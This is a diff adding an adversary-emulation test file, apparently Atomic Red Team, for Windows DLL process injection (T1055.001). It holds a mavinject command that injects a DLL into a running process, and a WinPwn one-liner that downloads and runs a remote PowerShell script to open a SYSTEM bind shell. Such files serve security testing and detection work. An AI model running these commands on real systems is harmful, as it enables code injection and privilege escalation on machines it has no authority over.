@@ -1,0 +1,35 @@
+technique_id: T1055.001
+name: 'Process Injection: Dynamic-link Library Injection'
+platform: windows
+tests:
+- name: Process Injection via mavinject.exe
+  description: 'Windows 10 Utility To Inject DLLS.
+
+
+    Upon successful execution, powershell.exe will download T1055.dll to disk. Powershell
+    will then spawn mavinject.exe to perform process injection in T1055.dll.
+
+    With default arguments, expect to see a MessageBox, with notepad''s icon in taskbar.'
+  command: '$mypid = #{process_id}
+
+    mavinject $mypid /INJECTRUNNING "#{dll_payload}"
+
+    Stop-Process -processname notepad
+
+    '
+  cleanup: ''
+  input_arguments:
+    process_id:
+      description: PID of input_arguments
+      type: string
+      default: (Start-Process notepad -PassThru).id
+    dll_payload:
+      description: DLL to Inject
+      type: path
+      default: PathToAtomicsFolder\T1055.001\src\x64\T1055.001.dll
+- name: WinPwn - Get SYSTEM shell - Bind System Shell using UsoClient DLL load technique
+  description: Get SYSTEM shell - Bind System Shell using UsoClient DLL load technique
+    via function of WinPwn
+  command: iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Get-System-Techniques/master/UsoDLL/Get-UsoClientDLLSystem.ps1')
+  cleanup: ''
+  input_arguments: {}
